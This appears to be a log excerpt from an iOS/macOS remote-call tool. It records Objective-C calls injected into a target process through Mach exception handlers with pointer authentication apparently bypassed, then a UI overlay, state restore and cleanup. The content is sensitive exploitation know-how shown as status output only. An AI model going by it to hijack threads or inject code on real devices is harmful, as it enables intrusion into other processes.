+RC DUO IO phase=transport-quiesce state=begin label=state-reply-objc:stringWithUTF8String: timeout_ms=180000
+RC DUO IO phase=transport-quiesce state=done label=state-reply-objc:stringWithUTF8String:
+RC DUO STATE_REPLY phase=objc:stringWithUTF8String: policy=mach-exception-bit-clear options=0x0000000001000042
+RC DUO CALL call=objc:stringWithUTF8String: mode=no-ptrauth function=0x0000000195354800 return=0xa0de851dd0dd0aa0 exception=1 code1=0x0000000000000401 valid=1
+RC DUO IO phase=transport-quiesce state=begin label=state-reply-objc:addAnimation:forKey: timeout_ms=180000
+RC DUO IO phase=transport-quiesce state=done label=state-reply-objc:addAnimation:forKey:
+RC DUO STATE_REPLY phase=objc:addAnimation:forKey: policy=mach-exception-bit-clear options=0x0000000001000042
+RC DUO CALL call=objc:addAnimation:forKey: mode=no-ptrauth function=0x0000000195354800 return=0x06000074529ec380 exception=1 code1=0x0000000000000401 valid=1
+RC DUO IO phase=transport-quiesce state=begin label=state-reply-objc:addAnimation:forKey: timeout_ms=180000
+RC DUO IO phase=transport-quiesce state=done label=state-reply-objc:addAnimation:forKey:
+RC DUO STATE_REPLY phase=objc:addAnimation:forKey: policy=mach-exception-bit-clear options=0x0000000001000042
+RC DUO CALL call=objc:addAnimation:forKey: mode=no-ptrauth function=0x0000000195354800 return=0x01000074529ee2e0 exception=1 code1=0x0000000000000401 valid=1
+RC DUO IO phase=transport-quiesce state=begin label=state-reply-objc:setHidden: timeout_ms=180000
+RC DUO IO phase=transport-quiesce state=done label=state-reply-objc:setHidden:
+RC DUO STATE_REPLY phase=objc:setHidden: policy=mach-exception-bit-clear options=0x0000000001000042
+RC DUO CALL call=objc:setHidden: mode=no-ptrauth function=0x0000000195354800 return=0x0600007454476a80 exception=1 code1=0x0000000000000401 valid=1
+RC DUO CALL overlay=PASS window=0x0100007442741400 image_view=0x060000744224cf00 restore=outer-run-loop
+RC DUO IO phase=transport-quiesce state=begin label=state-reply-restore timeout_ms=180000
+RC DUO IO phase=transport-quiesce state=done label=state-reply-restore
+RC DUO STATE_REPLY phase=restore policy=mach-exception-bit-clear options=0x0000000001000042
+RC DUO RESTORE fields=exact state=no-ptrauth-first-exception handler=retained
+RC DUO RESTORE verified=1 repeat_exception=0
+RC DUO IO phase=transport-quiesce state=begin label=post-target-resume timeout_ms=180000
+RC DUO IO phase=transport-quiesce state=done label=post-target-resume
+RC DUO RESULT function=getpid value=37 expected=37
+RC DUO PASS function=remote-call pid=37 thread=0xf3fffe24205888e0 restore=state,fields,task-guard handler=retained replaceable_same_boot=1
+RC DUO CLEANUP target_handler_retained=1 reason=threads-ro-rotated reboot_required=1
+Duo remote call passed=1 error=none
+Duo cleanup finished
+RemoteCall overall=PASS
+UI phase=5 (done!)
